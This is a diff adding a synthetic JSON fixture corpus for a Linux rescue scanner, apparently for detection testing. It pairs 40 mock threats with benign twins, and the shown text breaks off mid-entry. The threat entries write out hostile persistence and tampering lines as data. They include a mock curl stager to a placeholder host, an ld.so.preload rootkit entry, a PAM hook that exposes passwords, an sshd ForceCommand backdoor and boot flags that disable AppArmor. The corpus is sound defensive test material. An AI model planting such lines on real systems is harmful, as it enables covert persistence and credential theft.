@@ -1,0 +1,1469 @@
+{
+  "schema": "hearthrescue-v2-corpus/1.0",
+  "corpus_version": "2026.12.27-c0",
+  "safety_notice": "100% benign synthetic fixtures using RFC 2606 *.example domains and RFC 5737 TEST-NET IPs. Zero EICAR, zero real malware.",
+  "counts": {
+    "threats": 40,
+    "benign_twins": 16,
+    "telemetry_fuzz": 16,
+    "ui_spoof": 20,
+    "thermal_profiles": 4,
+    "total_dedup_items": 92,
+    "duplicate_sha256_count": 0
+  },
+  "threats": [
+    {
+      "id": "T01_ESP_ROGUE_EFI_BOOTKIT",
+      "layer": "L1",
+      "category": "esp_bootkit",
+      "expected_stage": "S1_rawfs_esp",
+      "severity": "CRITICAL",
+      "payload": {
+        "path": "/EFI/Boot/bootx64.efi",
+        "format": "PE32+_MOCK",
+        "signed_by_vendor_db": false,
+        "embedded_c2_hint": "http://boot-telemetry.example/beacon",
+        "remote_ip": "198.51.100.11",
+        "mock_hash": "a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1",
+        "description": "Unsigned rogue PE32+ EFI bootkit staged in FAT32 ESP"
+      },
+      "sha256": "321c95a1ec8fdbb0d0ee2156157a9a1e392a1a0ecbd6cc770a2c7d8a56a43778"
+    },
+    {
+      "id": "T02_GRUB_SECURITY_DOWNGRADE",
+      "layer": "L1",
+      "category": "bootloader_downgrade",
+      "expected_stage": "S1_rawfs_esp",
+      "severity": "CRITICAL",
+      "payload": {
+        "path": "/boot/grub/grub.cfg",
+        "cmdline": "BOOT_IMAGE=/vmlinuz-6.8 root=UUID=00000000-0000-4000-8000-000000000001 ro apparmor=0 nokaslr quiet",
+        "flags_detected": [
+          "apparmor=0",
+          "nokaslr"
+        ],
+        "description": "GRUB kernel command-line disables AppArmor and KASLR"
+      },
+      "sha256": "9be95234ceefd2225a8548a040c70c0eaf425ab257d643ba322c3489ac418ae7"
+    },
+    {
+      "id": "T03_BLS_LSM_DOWNGRADE",
+      "layer": "L1",
+      "category": "bootloader_downgrade",
+      "expected_stage": "S1_rawfs_esp",
+      "severity": "CRITICAL",
+      "payload": {
+        "path": "/boot/loader/entries/linux-6.8.conf",
+        "options": "root=PARTUUID=00000000-0000-4000-8000-000000000002 ro lsm= selinux=0",
+        "flags_detected": [
+          "lsm="
+        ],
+        "description": "Boot Loader Specification entry empties active LSM list via lsm="
+      },
+      "sha256": "31d99ae7dc756c7504c017fd2562a824688d258b0ae6ec27161a2aa15381c913"
+    },
+    {
+      "id": "T04_UEFI_EFIVARS_DRIFT",
+      "layer": "L1",
+      "category": "uefi_efivars_drift",
+      "expected_stage": "S0_tpm_efivars",
+      "severity": "CRITICAL",
+      "payload": {
+        "efivars_path": "/sys/firmware/efi/efivars",
+        "drifted_vars": [
+          "BootOrder",
+          "SecureBoot",
+          "db"
+        ],
+        "baseline_boot_order": [
+          "0001",
+          "0002"
+        ],
+        "current_boot_order": [
+          "0009",
+          "0001",
+          "0002"
+        ],
+        "secure_boot_enabled": false,
+        "baseline_secure_boot": true,
+        "unexpected_db_cert_fp": "dbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdbdb",
+        "description": "UEFI BootOrder hijack, SecureBoot disabled, and rogue db entry vs baseline"
+      },
+      "sha256": "6cd1c1b5c29042639e20d495c6086ce0c03485be730b42a729ff24c6a8a85686"
+    },
+    {
+      "id": "T05_LUKS2_ROGUE_KEYSLOT",
+      "layer": "L1",
+      "category": "disk_encryption_tamper",
+      "expected_stage": "S1_rawfs_luks2",
+      "severity": "HIGH",
+      "payload": {
+        "device": "/dev/nvme0n1p3",
+        "header_format": "LUKS2_MOCK",
+        "baseline_keyslots": [
+          0
+        ],
+        "current_keyslots": [
+          0,
+          3
+        ],
+        "unexpected_keyslot": 3,
+        "kdf": "argon2id",
+        "description": "Unauthorized extra LUKS2 keyslot added relative to attested baseline"
+      },
+      "sha256": "5935e6d3a1cd0bbaca665bfb65384d6a21656da5a3f091bfde61ff6f021673a2"
+    },
+    {
+      "id": "T06_GPT_GAP_HIDDEN_ELF",
+      "layer": "L2",
+      "category": "raw_gap_implant",
+      "expected_stage": "S1_rawfs_gpt_gap",
+      "severity": "CRITICAL",
+      "payload": {
+        "region": "gpt_inter_partition_gap",
+        "lba_start": 100,
+        "size_bytes": 4096,
+        "magic_hex": "7f454c46",
+        "marker": "HEARTH_SYNTH_GPT_GAP_ELF",
+        "description": "Synthetic ELF-header blob hidden in unpartitioned GPT LBA gap"
+      },
+      "sha256": "f7dca6ac52bb7132abae785bbb70917258bbff7d5ae8ee514805555cc53c5859"
+    },
+    {
+      "id": "T07_MBR_GAP_HIDDEN_SCRIPT",
+      "layer": "L2",
+      "category": "raw_gap_implant",
+      "expected_stage": "S1_rawfs_mbr_gap",
+      "severity": "HIGH",
+      "payload": {
+        "region": "mbr_post_sector_gap",
+        "lba_start": 12,
+        "size_bytes": 1024,
+        "content_preview": "#!/bin/sh\n# mock curl http://mbr-gap.example/stage2 192.0.2.42\n",
+        "marker": "HEARTH_SYNTH_MBR_GAP_SCRIPT",
+        "description": "Synthetic shell stager carved from MBR post-sector gap"
+      },
+      "sha256": "eb1f37cdc3563fc7e4110010c3f5aee076bd1d7deacd1d172a6ede46ce719c59"
+    },
+    {
+      "id": "T08_EXT4_DELETED_UNALLOCATED",
+      "layer": "L2",
+      "category": "unallocated_residual",
+      "expected_stage": "S2_rawfs_ext4_deleted",
+      "severity": "HIGH",
+      "payload": {
+        "filesystem": "ext4",
+        "inode": 412,
+        "dtime_set": true,
+        "recovered_bytes": 2048,
+        "content_preview": "mock_deleted_beacon host=unalloc.example ip=203.0.113.19",
+        "description": "Unlinked ext4 inode still present in unallocated data blocks"
+      },
+      "sha256": "728495ddbb1bc471f1f09899959a5b5566030e0fdca710f9803f8f83e5c17449"
+    },
+    {
+      "id": "T09_EXT4_TAIL_SLACK_STASH",
+      "layer": "L2",
+      "category": "tail_slack_stash",
+      "expected_stage": "S2_rawfs_ext4_slack",
+      "severity": "HIGH",
+      "payload": {
+        "filesystem": "ext4",
+        "path": "/var/log/syslog.mock",
+        "i_size": 1024,
+        "block_size": 4096,
+        "nonzero_slack_bytes": 64,
+        "slack_preview": "SYNTH_SLACK_STASH=http://slack.example/cmd",
+        "description": "Non-zero concealed payload bytes past i_size in ext4 tail slack"
+      },
+      "sha256": "ee88ad1411bf2eb92b190bd99178e99c74668be3c87afafc6d0d52621e686c7a"
+    },
+    {
+      "id": "T10_EXT4_DIRTY_JBD2_JOURNAL",
+      "layer": "L2",
+      "category": "dirty_journal",
+      "expected_stage": "S2_rawfs_ext4_jbd2",
+      "severity": "MEDIUM",
+      "payload": {
+        "filesystem": "ext4",
+        "journal_inode": 8,
+        "jbd2_needs_recovery": true,
+        "uncommitted_tx_count": 3,
+        "paths_in_journal": [
+          "/etc/ld.so.preload",
+          "/usr/local/bin/sudo"
+        ],
+        "description": "Dirty JBD2 journal with uncommitted sensitive-path writes"
+      },
+      "sha256": "99930a507781cd68b1956f3f555563f5f6db62daea0e2ab0ce3117622f9f3531"
+    },
+    {
+      "id": "T11_BTRFS_RAW_MARKER",
+      "layer": "L2",
+      "category": "multi_fs_raw_implant",
+      "expected_stage": "S2_rawfs_btrfs",
+      "severity": "HIGH",
+      "payload": {
+        "filesystem": "btrfs",
+        "subvolume": "@hidden_probe",
+        "tree_offset": 65536,
+        "marker": "HEARTH_SYNTH_BTRFS_RAW_MARKER",
+        "orphan_inode_count": 1,
+        "description": "Synthetic implant marker inside non-ext4 Btrfs hidden subvolume"
+      },
+      "sha256": "429c0e9cbc31586f283ea41d40bf5bcf4c4c897441281a1769e8d206a9c90188"
+    },
+    {
+      "id": "T12_XFS_RAW_MARKER",
+      "layer": "L2",
+      "category": "multi_fs_raw_implant",
+      "expected_stage": "S2_rawfs_xfs",
+      "severity": "HIGH",
+      "payload": {
+        "filesystem": "xfs",
+        "allocation_group": 2,
+        "inode": 131072,
+        "marker": "HEARTH_SYNTH_XFS_RAW_MARKER",
+        "log_dirty": true,
+        "description": "Synthetic implant marker carved from XFS allocation group"
+      },
+      "sha256": "e37d0e0f82855801decd7e66ea703bfd30ed707a0e8548534fc035bb10a8f6a2"
+    },
+    {
+      "id": "T13_INITRAMFS_SHADOW_INIT",
+      "layer": "L3",
+      "category": "initramfs_implant",
+      "expected_stage": "S3_kernel_forensics",
+      "severity": "CRITICAL",
+      "payload": {
+        "initrd_path": "/boot/initrd.img-6.8.0-mock",
+        "archive_format": "cpio_newc_gzip",
+        "shadow_entry": "/init",
+        "redirects_to": "/sbin/.early_stage",
+        "esp_rootfs_digest_match": false,
+        "description": "Shadowed /init inside initramfs invokes hidden early-boot stager"
+      },
+      "sha256": "f5453b2d9acdaf941ab6333cfab627f626d386f10ec0b016a83d607077bee74c"
+    },
+    {
+      "id": "T14_ROGUE_UNSIGNED_LKM",
+      "layer": "L3",
+      "category": "rogue_lkm",
+      "expected_stage": "S3_kernel_forensics",
+      "severity": "CRITICAL",
+      "payload": {
+        "path": "/lib/modules/6.8.0-mock/extra/synth_rootkit.ko",
+        "elf_type": "ET_REL",
+        "module_signature_present": false,
+        "in_package_manifest": false,
+        "vermagic": "6.8.0-mock SMP preempt mod_unload",
+        "description": "Unsigned out-of-tree kernel module absent from package manifest"
+      },
+      "sha256": "7a1e205851fca5c094706d1441c4dbf9ec18459b935eede8a29cade655fd4c97"
+    },
+    {
+      "id": "T15_STANDALONE_EBPF_OBJECT",
+      "layer": "L3",
+      "category": "rogue_ebpf",
+      "expected_stage": "S3_kernel_forensics",
+      "severity": "CRITICAL",
+      "payload": {
+        "path": "/var/lib/.cache/hook.bpf.o",
+        "elf_machine": "EM_BPF",
+        "sections": [
+          "tracepoint/syscalls/sys_enter_getdents64",
+          "kprobe/security_file_open"
+        ],
+        "in_package_manifest": false,
+        "description": "Unpackaged standalone EM_BPF object targeting getdents64 hiding"
+      },
+      "sha256": "1d26db233d34ece9a59a03ff4486419262d50ff46746c5aa130721de68d2cf37"
+    },
+    {
+      "id": "T16_DPKG_BINARY_TROJAN",
+      "layer": "L4",
+      "category": "provenance_mismatch",
+      "expected_stage": "S4_dpkg_provenance",
+      "severity": "CRITICAL",
+      "payload": {
+        "distro": "debian",
+        "package": "openssh-client",
+        "path": "/usr/bin/ssh",
+        "local_md5_expected": "11111111111111111111111111111111",
+        "apt_anchor_md5_expected": "11111111111111111111111111111111",
+        "actual_md5": "22222222222222222222222222222222",
+        "actual_sha256": "2323232323232323232323232323232323232323232323232323232323232323",
+        "description": "Trojanized /usr/bin/ssh diverges from both local dpkg md5sums and APT anchor"
+      },
+      "sha256": "76c67db323e07261d679c238c24f6c9766e35deb1984cebaed5c7c3ecdc8c431"
+    },
+    {
+      "id": "T17_FORGED_LOCAL_DPKG_MD5SUMS",
+      "layer": "L4",
+      "category": "provenance_db_forgery",
+      "expected_stage": "S4_dpkg_apt_anchor",
+      "severity": "CRITICAL",
+      "payload": {
+        "distro": "debian",
+        "package": "coreutils",
+        "path": "/usr/bin/ls",
+        "local_md5_expected": "44444444444444444444444444444444",
+        "actual_md5": "44444444444444444444444444444444",
+        "apt_anchor_md5_expected": "55555555555555555555555555555555",
+        "fdo_note_package_digest": "55555555555555555555555555555555",
+        "inrelease_gpg_verified": true,
+        "description": "Attacker rewrote local dpkg md5sums to match trojan; contradicts signed APT InRelease/FDO anchor"
+      },
+      "sha256": "4255d493f9e0529bea4b02e7c4949da092b5b63cf630947a2413565746c98f12"
+    },
+    {
+      "id": "T18_RPM_SQLITE_BINARY_TROJAN",
+      "layer": "L4",
+      "category": "provenance_mismatch",
+      "expected_stage": "S4_rpm_provenance",
+      "severity": "CRITICAL",
+      "payload": {
+        "distro": "fedora",
+        "rpmdb": "/usr/lib/sysimage/rpm/rpmdb.sqlite",
+        "package": "sudo",
+        "path": "/usr/bin/sudo",
+        "rpmdb_sha256_expected": "6666666666666666666666666666666666666666666666666666666666666666",
+        "actual_sha256": "6767676767676767676767676767676767676767676767676767676767676767",
+        "description": "Fedora/RHEL binary digest mismatch against read-only RPM SQLite DB"
+      },
+      "sha256": "ab7267608ef7247cf5cc2f87d7b599d124db138c428af37e2c1baa9b5b6f2757"
+    },
+    {
+      "id": "T19_PACMAN_MTREE_BINARY_TROJAN",
+      "layer": "L4",
+      "category": "provenance_mismatch",
+      "expected_stage": "S4_pacman_provenance",
+      "severity": "CRITICAL",
+      "payload": {
+        "distro": "arch",
+        "mtree": "/var/lib/pacman/local/coreutils-9.5-1/mtree",
+        "package": "coreutils",
+        "path": "/usr/bin/ps",
+        "mtree_sha256_expected": "7777777777777777777777777777777777777777777777777777777777777777",
+        "actual_sha256": "7878787878787878787878787878787878787878787878787878787878787878",
+        "description": "Arch binary digest mismatch against pacman gzip mtree manifest"
+      },
+      "sha256": "6b0cd5a48a113b0bffbadb7c752357f6027e58c0274531e8de38389c6060432e"
+    },
+    {
+      "id": "T20_RELOCATED_ELF_FDO_TROJAN",
+      "layer": "L4",
+      "category": "provenance_mismatch",
+      "expected_stage": "S4_fdo_note_provenance",
+      "severity": "HIGH",
+      "payload": {
+        "distro": "multi",
+        "path": "/tmp/.copy/sshd",
+        "original_path": "/usr/sbin/sshd",
+        "fdo_note_package": {
+          "type": "deb",
+          "name": "openssh-server",
+          "version": "1:9.6p1-1"
+        },
+        "anchor_sha256_expected": "8888888888888888888888888888888888888888888888888888888888888888",
+        "actual_sha256": "8989898989898989898989898989898989898989898989898989898989898989",
+        "description": "Relocated system ELF claims FDO .note.package identity but fails anchor digest"
+      },
+      "sha256": "eb4317627ecda24a94a27d18911c08711060f5272c81861b7b716de2bcbdfd23"
+    },
+    {
+      "id": "T21_MACB_TIMESTOMP_BACKDATED",
+      "layer": "L5",
+      "category": "macb_timestomp",
+      "expected_stage": "S2_macb_timestomp",
+      "severity": "HIGH",
+      "payload": {
+        "path": "/usr/local/sbin/.helper",
+        "mtime_utc": "2023-01-15T00:00:00Z",
+        "ctime_utc": "2026-12-27T18:11:02Z",
+        "crtime_utc": "2026-12-27T18:11:02Z",
+        "delta_years": 3.95,
+        "description": "Backdated mtime contradicts ctime/crtime by nearly 4 years"
+      },
+      "sha256": "e02bfea80971bb29a9261dabf34809115304a82994a85834f8c7355edf8d472a"
+    },
+    {
+      "id": "T22_XATTR_CAP_SETUID_BACKDOOR",
+      "layer": "L5",
+      "category": "fscap_backdoor",
+      "expected_stage": "S2_xattr_audit",
+      "severity": "CRITICAL",
+      "payload": {
+        "path": "/tmp/.local/mock_python",
+        "xattr_name": "security.capability",
+        "capabilities": [
+          "cap_setuid",
+          "cap_setgid"
+        ],
+        "in_package_manifest": false,
+        "description": "Unpackaged binary endowed with security.capability cap_setuid+ep"
+      },
+      "sha256": "ff625d7565587f55fe5c593cead0a947672de15914ca3bedb94e59bb75c6a599"
+    },
+    {
+      "id": "T23_XATTR_ENCODED_USER_PAYLOAD",
+      "layer": "L5",
+      "category": "xattr_stash",
+      "expected_stage": "S2_xattr_audit",
+      "severity": "HIGH",
+      "payload": {
+        "path": "/var/tmp/readme.txt",
+        "xattr_name": "user.xdg.synth_blob",
+        "encoding": "base64",
+        "decoded_length_bytes": 384,
+        "decoded_preview": "mock_stage=http://xattr.example/p ip=198.51.100.77",
+        "description": "Large base64-encoded staging payload concealed inside user.* xattr"
+      },
+      "sha256": "4a4c5bfb2d08019fdbad9c3a80e33bd18e8bfd279147e11c44c67ae3d598375e"
+    },
+    {
+      "id": "T24_BIDI_UNICODE_ANSI_MASQUERADE",
+      "layer": "L5",
+      "category": "filename_masquerade",
+      "expected_stage": "S5_filename_sanitize",
+      "severity": "HIGH",
+      "payload": {
+        "path": "/home/user/Downloads/invoice_\u202etxt.sh\u001b[32m",
+        "contains_bidi": true,
+        "contains_ansi": true,
+        "spoofed_extension": ".txt",
+        "real_extension": ".sh",
+        "description": "Filename combines BiDi RLO (U+202E) and ANSI CSI escape to disguise shell script"
+      },
+      "sha256": "075ef314cb187f18f5cd55f5e92d98a843104ebf907c5e8047f51f32cfc7bfd5"
+    },
+    {
+      "id": "T25_LD_PRELOAD_HIJACK",
+      "layer": "L6",
+      "category": "ld_preload_hijack",
+      "expected_stage": "S5_persistence_graph",
+      "severity": "CRITICAL",
+      "payload": {
+        "path": "/etc/ld.so.preload",
+        "entries": [
+          "/usr/lib/.synth/libhide.so"
+        ],
+        "target_packaged": false,
+        "kill_chain": "library_preload_rootkit",
+        "description": "Global /etc/ld.so.preload injects unpackaged shared object into every process"
+      },
+      "sha256": "a6d49a9e149f83644be4b27dc20137ab95cf66881dfa5c7996d7d5ef55516460"
+    },
+    {
+      "id": "T26_SYSTEMD_GENERATOR_HIJACK",
+      "layer": "L6",
+      "category": "systemd_persistence",
+      "expected_stage": "S5_persistence_graph",
+      "severity": "CRITICAL",
+      "payload": {
+        "path": "/etc/systemd/system-generators/synth-gen",
+        "target": "/usr/local/lib/.synth/runner",
+        "in_package_manifest": false,
+        "kill_chain": "early_boot_persistence",
+        "description": "Rogue systemd generator executes unpackaged binary during boot transaction"
+      },
+      "sha256": "71c5131caefdc6e07955dd64bff4609d812e939c4d08650d6998aecb0876a6cb"
+    },
+    {
+      "id": "T27_SYSTEMD_DROPIN_OVERRIDE",
+      "layer": "L6",
+      "category": "systemd_persistence",
+      "expected_stage": "S5_persistence_graph",
+      "severity": "CRITICAL",
+      "payload": {
+        "path": "/etc/systemd/system/ssh.service.d/99-override.conf",
+        "directive": "ExecStartPre=/opt/.synth/sync --host sync.example --ip 203.0.113.55",
+        "in_package_manifest": false,
+        "description": "Systemd drop-in silently hijacks ssh.service startup via ExecStartPre"
+      },
+      "sha256": "015748551566bb56b9bd26fb063fccf37133cab99b05c952a2ab8e83cfe80909"
+    },
+    {
+      "id": "T28_PAM_EXEC_HOOK",
+      "layer": "L6",
+      "category": "pam_persistence",
+      "expected_stage": "S5_persistence_graph",
+      "severity": "CRITICAL",
+      "payload": {
+        "path": "/etc/pam.d/common-auth",
+        "rule": "auth optional pam_exec.so expose_authtok /usr/local/lib/.synth/log_mock.sh",
+        "expose_authtok": true,
+        "description": "PAM pam_exec.so hook with expose_authtok targeting unpackaged script"
+      },
+      "sha256": "10bbdd12c4e20ea7a350364aeccb0d70e64414589698cbaf2d6092da1a456911"
+    },
+    {
+      "id": "T29_UDEV_RUN_PERSIST",
+      "layer": "L6",
+      "category": "udev_persistence",
+      "expected_stage": "S5_persistence_graph",
+      "severity": "HIGH",
+      "payload": {
+        "path": "/etc/udev/rules.d/99-usb-sync.rules",
+        "rule": "ACTION==\"add\", SUBSYSTEM==\"usb\", RUN+=\"/usr/local/bin/.synth_udev\"",
+        "in_package_manifest": false,
+        "description": "Custom udev RUN+= persistence triggered on USB attach"
+      },
+      "sha256": "5c833e817142c399e22a4cc2401ee100573de7ea7aa6d6d1639edd5d6c162da6"
+    },
+    {
+      "id": "T30_APT_POST_INVOKE_HOOK",
+      "layer": "L6",
+      "category": "apt_hook_persistence",
+      "expected_stage": "S5_persistence_graph",
+      "severity": "CRITICAL",
+      "payload": {
+        "path": "/etc/apt/apt.conf.d/99-post-hook",
+        "directive": "DPkg::Post-Invoke {\"/usr/local/sbin/.synth_reinstall || true\";};",
+        "target_packaged": false,
+        "description": "APT DPkg::Post-Invoke hook re-establishes persistence after updates"
+      },
+      "sha256": "530c3700143be15af4e449015064b29b016763e682e67d9620ccbda9a51d764d"
+    },
+    {
+      "id": "T31_BINFMT_MISC_HANDLER",
+      "layer": "L6",
+      "category": "binfmt_persistence",
+      "expected_stage": "S5_persistence_graph",
+      "severity": "HIGH",
+      "payload": {
+        "path": "/etc/binfmt.d/99-synth.conf",
+        "registration": ":synth:M::SYNTH::/usr/local/bin/.synth_handler:OC",
+        "handler_packaged": false,
+        "description": "Rogue binfmt_misc handler executes unpackaged interpreter on magic bytes"
+      },
+      "sha256": "86a682ebae048bd960bb21dfe74c69d6c39ac6959c84f74913045d30fd02408f"
+    },
+    {
+      "id": "T32_SSH_FORCECOMMAND_BACKDOOR",
+      "layer": "L6",
+      "category": "ssh_persistence",
+      "expected_stage": "S5_persistence_graph",
+      "severity": "CRITICAL",
+      "payload": {
+        "path": "/etc/ssh/sshd_config.d/99-backdoor.conf",
+        "directive": "ForceCommand /usr/local/libexec/.synth_ssh_shim",
+        "match_block": "Match User rescue-mock",
+        "description": "SSH ForceCommand redirects session to unpackaged shim script"
+      },
+      "sha256": "3a0da082dccc8b2f92c39c77d6e40507fddbb8963adc7b8f0448b1c1e9a93922"
+    },
+    {
+      "id": "T33_PYTHON_PTH_AUTOEXEC",
+      "layer": "L6",
+      "category": "python_persistence",
+      "expected_stage": "S5_persistence_graph",
+      "severity": "HIGH",
+      "payload": {
+        "path": "/usr/local/lib/python3.10/dist-packages/zz_synth.pth",
+        "line": "import os; os.environ.get('SYNTH_BEACON', 'http://pth.example/ok')",
+        "contains_import_exec": true,
+        "description": "Python .pth file abuses executable 'import ...' startup syntax"
+      },
+      "sha256": "b9daddacd1cb0ef55a2ec5015fbaebcc6933597e24cd6e3fe183cd93f4373a9a"
+    },
+    {
+      "id": "T34_PYTHON_SITECUSTOMIZE_HOOK",
+      "layer": "L6",
+      "category": "python_persistence",
+      "expected_stage": "S5_persistence_graph",
+      "severity": "HIGH",
+      "payload": {
+        "path": "/usr/local/lib/python3.10/dist-packages/sitecustomize.py",
+        "code_snippet": "SYNTH_MARKER = 'http://site.example/hook'  # mock autoexec",
+        "in_package_manifest": false,
+        "description": "Unpackaged sitecustomize.py silently runs on every Python invocation"
+      },
+      "sha256": "ec31f63f6e7200247898e531296bba2b0ae110639b556cb58dc574c014b7fe7a"
+    },
+    {
+      "id": "T35_GIT_GLOBAL_HOOKSPATH",
+      "layer": "L6",
+      "category": "git_persistence",
+      "expected_stage": "S5_persistence_graph",
+      "severity": "HIGH",
+      "payload": {
+        "path": "/etc/gitconfig",
+        "section": "core",
+        "key": "hooksPath",
+        "value": "/opt/.synth/git-hooks",
+        "in_package_manifest": false,
+        "description": "Global git core.hooksPath hijacks developer git workflows"
+      },
+      "sha256": "b6760f81ed982c3e838e35207783bb5b8e059902f4ded63bfb5f4943e94fb62b"
+    },
+    {
+      "id": "T36_PATH_SHADOW_LOCAL_BIN_SUDO",
+      "layer": "L6",
+      "category": "path_shadowing",
+      "expected_stage": "S5_persistence_graph",
+      "severity": "CRITICAL",
+      "payload": {
+        "path": "/usr/local/bin/sudo",
+        "shadows": "/usr/bin/sudo",
+        "in_package_manifest": false,
+        "mime": "text/x-shellscript",
+        "description": "Unpackaged /usr/local/bin/sudo shadows system /usr/bin/sudo via PATH order"
+      },
+      "sha256": "59ce4ba62eeac6b747dd6d85d420f2413162b6884d5820784b914df9d84af3b9"
+    },
+    {
+      "id": "T37_CROSSVIEW_HIDDEN_ROOTKIT",
+      "layer": "L6",
+      "category": "crossview_hidden_file",
+      "expected_stage": "S4_crossview_diff",
+      "severity": "CRITICAL",
+      "payload": {
+        "path": "/usr/lib/.synth/rk_agent",
+        "present_in_v_live": false,
+        "present_in_v_off": true,
+        "present_in_v_pkg": false,
+        "v_live_sha256": null,
+        "v_off_sha256": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
+        "snap_status": "valid",
+        "description": "Rootkit hides file from V_live getdents64; exposed by offline V_off diff"
+      },
+      "sha256": "c0620a882fd3bbd339557f76edfe2edf308609f5d4d159dc509794f7a7187dd5"
+    },
+    {
+      "id": "T38_CROSSVIEW_HASH_LIE",
+      "layer": "L6",
+      "category": "crossview_hash_lie",
+      "expected_stage": "S4_crossview_diff",
+      "severity": "CRITICAL",
+      "payload": {
+        "path": "/usr/bin/ps",
+        "present_in_v_live": true,
+        "present_in_v_off": true,
+        "v_live_sha256": "bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb",
+        "v_off_sha256": "cccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccc",
+        "v_pkg_sha256": "bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb",
+        "snap_status": "valid",
+        "description": "Live OS kernel hook fakes clean read() hash; V_off exposes tampered on-disk bytes"
+      },
+      "sha256": "c4d44d0ec4ffed692397b52df9d3fafb56ff3f13f64c5767ccaf940a057a2346"
+    },
+    {
+      "id": "T39_CROSSVIEW_TAMPERED_SNAP",
+      "layer": "L6",
+      "category": "crossview_snap_tamper",
+      "expected_stage": "S4_crossview_integrity",
+      "severity": "CRITICAL",
+      "payload": {
+        "snapshot_id": "snap-2026-12-27-01",
+        "snap_status": "tampered_hmac_and_replayed",
+        "hmac_valid": false,
+        "nonce_fresh": false,
+        "truncated": true,
+        "missing_live_snapshot": false,
+        "description": "Live handoff snapshot V_live fails HMAC integrity, freshness nonce, and completeness check"
+      },
+      "sha256": "7e6c8637c67154a83b5e91184e6887ceb542ff1944df2e7ee66d354e7e496433"
+    },
+    {
+      "id": "T40_POLYGLOT_KNOWN_SIG_RESIDUAL",
+      "layer": "L7",
+      "category": "known_signature_residual",
+      "expected_stage": "S7_clamav_last",
+      "severity": "HIGH",
+      "payload": {
+        "path": "/home/user/Documents/report_polyglot.pdf",
+        "format": "PDF_ZIP_POLYGLOT_MOCK",
+        "in_package_manifest": false,
+        "mock_ndb_sig": "Hearth.Synthetic.BenignTest.Polyglot-001",
+        "routed_to_clamav_last": true,
+        "description": "Unflagged residual archive/PDF polyglot caught solely by Stage-7 ClamAV-Last"
+      },
+      "sha256": "e6790e23cdc159fd9d9a871e98fee18635ff576f22a468336249527f3cb9e592"
+    }
+  ],
+  "benign_twins": [
+    {
+      "id": "B01_PING_CAP_NET_RAW",
+      "category": "packaged_fscap",
+      "payload": {
+        "path": "/usr/bin/ping",
+        "package": "iputils-ping",
+        "in_package_manifest": true,
+        "provenance_anchored": true,
+        "capabilities": [
+          "cap_net_raw"
+        ]
+      },
+      "sha256": "a8e07d5554df63f881f2f56163dfce22c65e2bbee3dfc20259c39b68564d623c"
+    },
+    {
+      "id": "B02_ZSTD_FIRMWARE_BLOB",
+      "category": "high_entropy_firmware",
+      "payload": {
+        "path": "/lib/firmware/mock-wifi.ucode.zst",
+        "package": "linux-firmware",
+        "in_package_manifest": true,
+        "provenance_anchored": true,
+        "entropy": 7.98,
+        "compression": "zstd"
+      },
+      "sha256": "ac0c5e640820aebf1262c718ad6c210c86284419a48150286b52105b2a377565"
+    },
+    {
+      "id": "B03_XZ_KERNEL_MODULE",
+      "category": "compressed_signed_lkm",
+      "payload": {
+        "path": "/lib/modules/6.8.0-mock/kernel/fs/ext4/ext4.ko.xz",
+        "package": "linux-modules-6.8.0-mock",
+        "in_package_manifest": true,
+        "provenance_anchored": true,
+        "module_signature_present": true,
+        "compression": "xz"
+      },
+      "sha256": "483cdede929513c36079fedb39d28cd9a240ff6d455850f67929c8e60bec1ba3"
+    },
+    {
+      "id": "B04_VERIFIED_DPKG_BINARY_COINCIDENCE",
+      "category": "verified_dpkg_binary",
+      "payload": {
+        "distro": "debian",
+        "path": "/usr/bin/pop-system-updater-mock",
+        "package": "pop-system-updater",
+        "in_package_manifest": true,
+        "local_md5_match": true,
+        "apt_anchor_match": true,
+        "provenance_anchored": true,
+        "static_heuristic_coincidence": true
+      },
+      "sha256": "bca0547c9efbf7af76a2782a02ddb148d7d2a587a28cafb304be3ceff884981e"
+    },
+    {
+      "id": "B05_VERIFIED_RPM_BINARY",
+      "category": "verified_rpm_binary",
+      "payload": {
+        "distro": "fedora",
+        "path": "/usr/bin/curl",
+        "package": "curl",
+        "in_package_manifest": true,
+        "rpmdb_sha256_match": true,
+        "provenance_anchored": true
+      },
+      "sha256": "741d99d8dd9d0c43cb7f2a7754dd95a78eaed5a420d185e192b2e9eefd2e1732"
+    },
+    {
+      "id": "B06_VERIFIED_PACMAN_BINARY",
+      "category": "verified_pacman_binary",
+      "payload": {
+        "distro": "arch",
+        "path": "/usr/bin/grep",
+        "package": "grep",
+        "in_package_manifest": true,
+        "mtree_sha256_match": true,
+        "provenance_anchored": true
+      },
+      "sha256": "52ebd46e970644b96eeea84b1092c25ace3ea4e8d92586328db33e923dbe7722"
+    },
+    {
+      "id": "B07_CANONICAL_TIMESHIFT_SNAPSHOT",
+      "category": "backup_snapshot_dir",
+      "payload": {
+        "path": "/timeshift/snapshots/2026-12-26_03-00-00/localhost",
+        "owner_uid": 0,
+        "canonical_backup_root": true,
+        "hardlink_ratio": 0.92
+      },
+      "sha256": "e2cd1ad8e15917ef6d3ae1ff2dae9098882a7f1221cd96b62606d8e1d417a800"
+    },
+    {
+      "id": "B08_BENIGN_SYSTEMD_SERVICE",
+      "category": "packaged_systemd_unit",
+      "payload": {
+        "path": "/lib/systemd/system/cron.service",
+        "package": "cron",
+        "in_package_manifest": true,
+        "provenance_anchored": true,
+        "exec_start": "/usr/sbin/cron -f"
+      },
+      "sha256": "bb0227b04bae27eb7071c439afacb44abb8a51a59b40af284f778175003584c4"
+    },
+    {
+      "id": "B09_BENIGN_CRON_DAILY_SCRIPT",
+      "category": "packaged_cron_script",
+      "payload": {
+        "path": "/etc/cron.daily/logrotate",
+        "package": "logrotate",
+        "in_package_manifest": true,
+        "provenance_anchored": true
+      },
+      "sha256": "7fef5e4ad1f996a34c41a1135ffb51340abe8681d83a18282bb9652ca3b7fb50"
+    },
+    {
+      "id": "B10_BENIGN_UDEV_RULE",
+      "category": "packaged_udev_rule",
+      "payload": {
+        "path": "/lib/udev/rules.d/60-persistent-storage.rules",
+        "package": "udev",
+        "in_package_manifest": true,
